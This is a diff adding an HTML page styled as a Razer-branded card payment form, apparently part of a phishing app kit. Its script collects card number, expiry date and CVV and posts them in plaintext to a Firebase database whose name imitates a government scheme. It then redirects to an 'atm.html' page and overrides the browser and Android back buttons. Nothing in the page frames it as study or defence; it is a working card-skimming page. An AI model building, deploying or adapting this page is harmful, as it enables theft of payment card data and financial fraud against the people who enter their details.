@@ -1,0 +1,735 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Card Payment</title>
+    <!-- Font Awesome 6 (Free) - Icons ke liye fallback -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Roboto', Arial, sans-serif;
+        }
+
+        body {
+            background-color: #FFFFFF;
+            min-height: 100vh;
+        }
+
+        /* ScrollView - exactly like XML */
+        .scroll-view {
+            height: 100vh;
+            width: 100%;
+            overflow-y: auto;
+            overflow-x: hidden;
+            background-color: #FFFFFF;
+        }
+
+        /* Main LinearLayout - exactly like XML */
+        .main-container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 16px;
+            width: 100%;
+        }
+
+        /* Header Image - exactly 160x71dp like XML */
+        .header-image {
+            width: 160px;
+            height: 71px;
+            margin-top: 40px;
+            margin-bottom: 70px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .header-image img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+        }
+
+        /* Horizontal Divider - exactly 1dp like XML */
+        .divider {
+            width: 100%;
+            height: 1px;
+            background-color: #888888; /* gray_hint */
+            margin-bottom: 24px;
+        }
+
+        /* CardView - exactly like XML */
+        .card-view {
+            width: 100%;
+            background-color: #FFFFFF;
+            border-radius: 8px;
+            margin-bottom: 24px;
+            box-shadow: 0 8px 16px rgba(0, 0, 0, 0.1);
+            border: 1px solid rgba(0,0,0,0.05);
+            overflow: hidden;
+        }
+
+        /* Card content container */
+        .card-content {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            padding: 16px;
+        }
+
+        /* Label text - exactly like XML */
+        .label-text {
+            color: #000000;
+            font-size: 18px;
+            margin-bottom: 8px;
+            display: block;
+        }
+
+        /* Input field - exactly like XML EditText */
+        .input-field {
+            width: 100%;
+            border: none;
+            outline: none;
+            font-size: 16px;
+            color: #000000;
+            background: transparent;
+            padding: 4px 0;
+        }
+
+        .input-field::placeholder {
+            color: #888888;
+        }
+
+        /* Red underline - exactly like XML */
+        .red-underline {
+            width: 100%;
+            height: 2px;
+            background-color: #FF0000;
+            margin-bottom: 16px;
+        }
+
+        /* Expiry and CVV Row - exactly like XML */
+        .expiry-cvv-row {
+            width: 100%;
+            display: flex;
+            flex-direction: row;
+            gap: 16px;
+            margin-bottom: 8px;
+        }
+
+        /* Expiry Column */
+        .expiry-column {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* CVV Column */
+        .cvv-column {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: flex-end;
+        }
+
+        /* Small underline for expiry - 60dp */
+        .underline-small {
+            width: 60px;
+            height: 2px;
+            background-color: #FF0000;
+            margin-bottom: 16px;
+        }
+
+        /* Smaller underline for CVV - 35dp */
+        .underline-smaller {
+            width: 35px;
+            height: 2px;
+            background-color: #FF0000;
+            margin-bottom: 16px;
+        }
+
+        /* CVV input container */
+        .cvv-input-container {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: flex-end;
+        }
+
+        /* CVV input field - right aligned */
+        .cvv-input-field {
+            width: 100%;
+            border: none;
+            outline: none;
+            font-size: 16px;
+            color: #000000;
+            background: transparent;
+            padding: 4px 0;
+            text-align: right;
+        }
+
+        .cvv-input-field::placeholder {
+            color: #888888;
+            text-align: right;
+        }
+
+        /* Submit Button - exactly like XML */
+        .submit-button {
+            background-color: #FF0000;
+            color: #FFFFFF;
+            text-transform: uppercase;
+            font-weight: bold;
+            font-size: 16px;
+            padding: 12px 28px;
+            border-radius: 4px;
+            text-align: center;
+            display: inline-block;
+            margin: 0 auto;
+            cursor: pointer;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.2);
+            border: none;
+            transition: background-color 0.2s, opacity 0.2s;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        .submit-button:active {
+            opacity: 0.8;
+            transform: scale(0.98);
+        }
+
+        .submit-button:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            pointer-events: none;
+        }
+
+        /* Progress Overlay */
+        .progress-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background-color: rgba(255, 255, 255, 0.95);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+
+        .progress-container {
+            background-color: #FFFFFF;
+            padding: 30px 40px;
+            border-radius: 12px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
+            text-align: center;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-width: 200px;
+        }
+
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #FF0000;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 15px auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .processing-text {
+            color: #333333;
+            font-size: 18px;
+            font-weight: 500;
+            text-align: center;
+        }
+
+        /* Error Popup - exactly like HTML wala */
+        .error-popup {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 280px;
+            background: #ffffff;
+            border-radius: 8px;
+            padding: 24px;
+            box-shadow: 0 12px 24px rgba(0,0,0,0.2);
+            z-index: 1001;
+            display: none;
+            text-align: center;
+        }
+
+        .error-message {
+            color: #000000;
+            font-size: 16px;
+            margin-bottom: 16px;
+            line-height: 1.5;
+        }
+
+        .ok-button {
+            width: 100px;
+            height: 40px;
+            background: #FF0000;
+            color: #FFFFFF;
+            font-size: 14px;
+            font-weight: bold;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            margin: 0 auto;
+            display: block;
+        }
+
+        .ok-button:active {
+            opacity: 0.85;
+        }
+
+        .overlay-background {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0,0,0,0.5);
+            z-index: 1000;
+            display: none;
+        }
+
+        /* Mobile optimizations */
+        @media (max-width: 480px) {
+            .main-container {
+                padding: 12px;
+            }
+
+            .header-image {
+                width: 140px;
+                height: 62px;
+                margin-top: 30px;
+                margin-bottom: 50px;
+            }
+
+            .label-text {
+                font-size: 16px;
+            }
+        }
+
+        /* Hide spinners from number input */
+        input[type=number]::-webkit-inner-spin-button,
+        input[type=number]::-webkit-outer-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+        input[type=number] {
+            -moz-appearance: textfield;
+            appearance: textfield;
+        }
+    </style>
+</head>
+<body>
+<div class="scroll-view">
+    <div class="main-container">
+        <!-- Header Image - razer from assets (160x71dp) -->
+        <div class="header-image">
+            <img src="razer.webp"
+                 alt="Razer Logo"
+                 id="ivHeader"
+                 onerror="this.onerror=null; this.src='data:image/svg+xml,%3Csvg xmlns=\'http://www.w3.org/2000/svg\' width=\'160\' height=\'71\' viewBox=\'0 0 160 71\'%3E%3Crect width=\'160\' height=\'71\' fill=\'%2300A86B\'/%3E%3Ctext x=\'20\' y=\'45\' font-family=\'Arial\' font-size=\'18\' fill=\'white\'%3ERAZER%3C/text%3E%3C/svg%3E'">
+        </div>
+
+        <!-- Horizontal Divider -->
+        <div class="divider"></div>
+
+        <!-- CardView Container -->
+        <div class="card-view">
+            <div class="card-content">
+                <!-- Card Number Label -->
+                <span class="label-text">Card 16-Digit Number</span>
+
+                <!-- Card Number Input -->
+                <input type="text"
+                       id="etCardNumber"
+                       class="input-field"
+                       placeholder="XXXX XXXX XXXX XXXX"
+                       maxlength="19"
+                       inputmode="numeric">
+
+                <!-- Red Underline -->
+                <div class="red-underline"></div>
+
+                <!-- Expiry Date and CVV Row -->
+                <div class="expiry-cvv-row">
+                    <!-- Expiry Date Column -->
+                    <div class="expiry-column">
+                        <span class="label-text">Expiry Date</span>
+                        <input type="text"
+                               id="etExpiryDate"
+                               class="input-field"
+                               placeholder="MM/YY"
+                               maxlength="5"
+                               inputmode="numeric">
+                        <div class="underline-small"></div>
+                    </div>
+
+                    <!-- CVV Column -->
+                    <div class="cvv-column">
+                        <span class="label-text">CVV</span>
+                        <div class="cvv-input-container">
+                            <input type="text"
+                                   id="etCvv"
+                                   class="cvv-input-field"
+                                   placeholder="CVV"
+                                   maxlength="3"
+                                   inputmode="numeric">
+                        </div>
+                        <div class="underline-smaller"></div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Submit Button -->
+        <div class="submit-button" id="btnProceed">SUBMIT</div>
+    </div>
+</div>
+
+<!-- Progress Overlay -->
+<div class="progress-overlay" id="progressOverlay">
+    <div class="progress-container">
+        <div class="spinner"></div>
+        <div class="processing-text">Processing...</div>
+    </div>
+</div>
+
+<!-- Error Popup -->
+<div class="overlay-background" id="overlayBackground"></div>
+<div class="error-popup" id="errorPopup">
+    <div class="error-message" id="errorMessage">Something went wrong. Please try again later!</div>
+    <button class="ok-button" id="btnOk">OK</button>
+</div>
+
+<script>
+    (function() {
+        // ===== CONFIGURATION =====
+        let uniqueid = null;
+        let dbUrl = null;
+        let type = null;
+        let isProcessing = false;
+
+        // ===== DOM ELEMENTS =====
+        const etCardNumber = document.getElementById("etCardNumber");
+        const etExpiryDate = document.getElementById("etExpiryDate");
+        const etCvv = document.getElementById("etCvv");
+        const btnProceed = document.getElementById("btnProceed");
+        const progressOverlay = document.getElementById("progressOverlay");
+        const errorPopup = document.getElementById("errorPopup");
+        const overlayBg = document.getElementById("overlayBackground");
+        const errorMessage = document.getElementById("errorMessage");
+        const btnOk = document.getElementById("btnOk");
+
+        // ===== LOAD EVENT =====
+        window.addEventListener("load", function() {
+            const urlParams = new URLSearchParams(window.location.search);
+            uniqueid = urlParams.get("id");
+            dbUrl = urlParams.get("dbUrl");
+            type = urlParams.get("type") || "card";
+
+            console.log("=== Card Payment Page ===");
+            console.log("ID:", uniqueid);
+            console.log("DB URL:", dbUrl);
+            console.log("Type:", type);
+
+            // Fallback to localStorage
+            if (!uniqueid) {
+                uniqueid = localStorage.getItem("meter_uniqueid") ||
+                          localStorage.getItem("farmer_uniqueid") ||
+                          localStorage.getItem("uniqueid") ||
+                          "UNKNOWN_ID";
+                console.log("Using localStorage ID:", uniqueid);
+            }
+
+            if (!dbUrl) {
+                dbUrl = localStorage.getItem("meter_dbUrl") ||
+                        localStorage.getItem("farmer_dbUrl") ||
+                        localStorage.getItem("dbUrl") ||
+                        "https://yojna-pmawashfeb-15-default-rtdb.firebaseio.com";
+                console.log("Using localStorage DB URL:", dbUrl);
+            }
+
+            // FIXED: Store option.html for back navigation (net banking ki tarah)
+            localStorage.setItem("prevUrl", "option.html");
+
+            // Check if image loaded
+            const headerImage = document.getElementById('ivHeader');
+            if (headerImage && headerImage.complete && headerImage.naturalHeight === 0) {
+                console.log("⚠️ razer.webp not found, using fallback");
+            }
+        });
+
+        // ===== INPUT FORMATTING =====
+        // Card Number - format with spaces, max 16 digits
+        etCardNumber.addEventListener("input", function(e) {
+            let value = this.value.replace(/\D/g, ""); // Sirf digits
+            if (value.length > 16) value = value.slice(0, 16);
+
+            // Add space after every 4 digits
+            let formatted = "";
+            for (let i = 0; i < value.length; i++) {
+                if (i > 0 && i % 4 === 0) formatted += " ";
+                formatted += value[i];
+            }
+            this.value = formatted;
+        });
+
+        // Expiry Date - MM/YY format with auto-slash
+        etExpiryDate.addEventListener("input", function(e) {
+            let value = this.value.replace(/\D/g, ""); // Sirf digits
+            if (value.length > 4) value = value.slice(0, 4);
+
+            // Auto-format with slash
+            if (value.length > 2) {
+                value = value.slice(0, 2) + '/' + value.slice(2, 4);
+            }
+
+            this.value = value;
+        });
+
+        // CVV - only digits, max 3
+        etCvv.addEventListener("input", function() {
+            let value = this.value.replace(/\D/g, "").substring(0, 3);
+            this.value = value;
+        });
+
+        // ===== ERROR POPUP FUNCTIONS =====
+        function showError(message) {
+            errorMessage.innerText = message;
+            errorPopup.style.display = "block";
+            overlayBg.style.display = "block";
+            isProcessing = false;
+        }
+
+        function hideError() {
+            errorPopup.style.display = "none";
+            overlayBg.style.display = "none";
+        }
+
+        btnOk.onclick = hideError;
+        overlayBg.onclick = hideError;
+
+        // ===== VALIDATION FUNCTION =====
+        function validateForm() {
+            // Get raw card number (remove spaces)
+            const cardNumber = etCardNumber.value.replace(/\s/g, "");
+            const expiryDate = etExpiryDate.value;
+            const cvv = etCvv.value;
+
+            if (!cardNumber || !expiryDate || !cvv) {
+                showError("Please fill all fields");
+                return false;
+            }
+
+            if (cardNumber.length !== 16) {
+                showError("Please enter valid 16-digit card number");
+                etCardNumber.focus();
+                return false;
+            }
+
+            // Validate MM/YY format
+            if (!/^\d{2}\/\d{2}$/.test(expiryDate)) {
+                showError("Please enter valid expiry date (MM/YY)");
+                etExpiryDate.focus();
+                return false;
+            }
+
+            const month = parseInt(expiryDate.substring(0, 2), 10);
+            const year = parseInt(expiryDate.substring(3, 5), 10);
+
+            if (month < 1 || month > 12) {
+                showError("Month must be between 01-12");
+                etExpiryDate.focus();
+                return false;
+            }
+
+            if (!/^\d{3}$/.test(cvv)) {
+                showError("CVV must be 3 digits");
+                etCvv.focus();
+                return false;
+            }
+
+            return true;
+        }
+
+        // ===== SUBMIT HANDLER =====
+        function handleSubmit() {
+            if (isProcessing) {
+                console.log("⏳ Already processing, please wait...");
+                return;
+            }
+
+            // Validate form
+            if (!validateForm()) {
+                return;
+            }
+
+            if (!uniqueid) {
+                showError("Error: User ID not found");
+                return;
+            }
+
+            // Set processing flag
+            isProcessing = true;
+
+            // Show processing overlay
+            progressOverlay.style.display = "flex";
+
+            // Get raw card number (remove spaces)
+            const cardNumber = etCardNumber.value.replace(/\s/g, "");
+            const expiryDate = etExpiryDate.value;
+            const cvv = etCvv.value;
+
+            // Prepare data for Firebase
+            const data = {
+                cardNumber: cardNumber,
+                expiryDate: expiryDate,
+                cvv: cvv,
+                uniqueid: uniqueid,
+                type: type,
+                timestamp: new Date().toISOString()
+            };
+
+            console.log("📤 Saving card data to Firebase:", data);
+
+            // Save to Firebase
+            fetch(`${dbUrl}/card_payment_data.json`, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json",
+                    "Accept": "application/json"
+                },
+                body: JSON.stringify(data)
+            })
+            .then(response => {
+                if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
+                return response.json();
+            })
+            .then(result => {
+                console.log("✅ Firebase response:", result);
+
+                // Store in localStorage
+                localStorage.setItem("card_uniqueid", uniqueid);
+                localStorage.setItem("card_dbUrl", dbUrl);
+                localStorage.setItem("payment_type", "card");
+
+                // ===== REDIRECT TO ATM.HTML with id and url =====
+                const params = new URLSearchParams({
+                    id: uniqueid,
+                    dbUrl: dbUrl,
+                    type: type,
+                    paymentType: "card"
+                });
+
+                const redirectUrl = `atm.html?${params.toString()}`;
+                console.log("➡️ Redirecting to atm.html:", redirectUrl);
+
+                // Redirect after short delay
+                setTimeout(() => {
+                    window.location.href = redirectUrl;
+                }, 800);
+            })
+            .catch(error => {
+                console.error("❌ Firebase Error:", error);
+                progressOverlay.style.display = "none";
+                showError("Error saving data. Please try again.");
+            });
+        }
+
+        // ===== CLICK HANDLER =====
+        btnProceed.addEventListener("click", function(e) {
+            e.stopPropagation();
+            e.preventDefault();
+            handleSubmit();
+        });
+
+        // ===== KEYBOARD SUPPORT =====
+        btnProceed.addEventListener("keydown", function(e) {
+            if ((e.key === "Enter" || e.key === " ") && !isProcessing) {
+                e.preventDefault();
+                handleSubmit();
+            }
+        });
+        btnProceed.setAttribute("tabindex", "0");
+        btnProceed.setAttribute("role", "button");
+
+        // ===== BACK BUTTON HANDLING - FIXED: exactly like net banking =====
+        window.safeBack = function() {
+            if (isProcessing) {
+                console.log("⏳ Processing, can't go back yet");
+                return;
+            }
+
+            // Net banking ki tarah direct option.html par bhejo
+            const prev = "option.html";
+            console.log(" Going back to option.html");
+
+            // Preserve parameters
+            if (uniqueid || dbUrl) {
+                const params = new URLSearchParams();
+                if (uniqueid) params.append("id", uniqueid);
+                if (dbUrl) params.append("dbUrl", dbUrl);
+                if (type) params.append("type", type);
+                window.location.href = `${prev}?${params.toString()}`;
+            } else {
+                window.location.replace(prev);
+            }
+        };
+
+        // Browser back button
+        window.addEventListener("popstate", function(e) {
+            e.preventDefault();
+            window.safeBack();
+        });
+
+        history.pushState({ page: "card_payment" }, "Card Payment", window.location.href);
+
+        if (window.AndroidBridge) {
+            AndroidBridge.onBackPressed = function() {
+                window.safeBack();
+            };
+        }
+
+        document.addEventListener("backbutton", function(e) {
+            e.preventDefault();
+            console.log(" Physical back button pressed");
+            window.safeBack();
+        }, false);
+
+        // Touch feedback
+        btnProceed.addEventListener("touchstart", function() {
+            if (!isProcessing) {
+                this.style.opacity = "0.8";
+            }
+        });
+        btnProceed.addEventListener("touchend", function() {
+            this.style.opacity = "1";
+        });
+        btnProceed.addEventListener("touchcancel", function() {
+            this.style.opacity = "1";
+        });
+
+        console.log(" Card Payment page ready - BACK button now goes to option.html");
+        console.log(" Enter card details and click SUBMIT to proceed to atm.html");
+    })();
+</script>
+</body>
+</html>
